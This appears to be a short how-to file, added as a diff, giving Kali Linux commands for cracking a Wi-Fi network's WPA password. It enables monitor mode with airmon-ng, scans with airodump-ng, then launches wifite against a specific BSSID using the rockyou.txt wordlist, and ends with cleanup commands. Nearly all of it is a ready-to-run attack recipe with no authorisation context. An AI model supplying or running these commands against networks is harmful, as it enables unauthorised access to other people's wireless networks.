@@ -1,0 +1,38 @@
+🔍 Step-by-Step: Find BSSID
+1. Start Monitor Mode
+
+sudo airmon-ng start wlan0
+
+    This will enable monitor mode on your adapter (usually becomes wlan0mon).
+
+2. Scan for Nearby Wi-Fi Networks
+
+sudo airodump-ng wlan0mon
+
+Let it run for 15–30 seconds so it can detect all nearby networks.
+3. Look for Your Network
+
+You’ll see a list like this:
+BSSID	ESSID	CH	ENC	PWR
+00:11:22:33:44:55	MyWiFi	6	WPA2	-40
+
+    BSSID = MAC address of the router (what you need)
+
+    ESSID = Wi-Fi network name
+
+✅ Once you’ve got the BSSID...
+
+Plug it into this command:
+
+sudo wifite --bssid 92:4B:9A:EA:DF:15 --wpa --dict /home/kali/Downloads/rockyou.txt --kill
+
+and then the attack starts to stop it type:
+airmon-ng stop wlan0mon 
+or non root terminal>
+ pkexec airmon-ng stop wlan0mon
+
+
+
+then lastly if your newtork did not come back type this and there you go:
+service NetworkManager restart
+
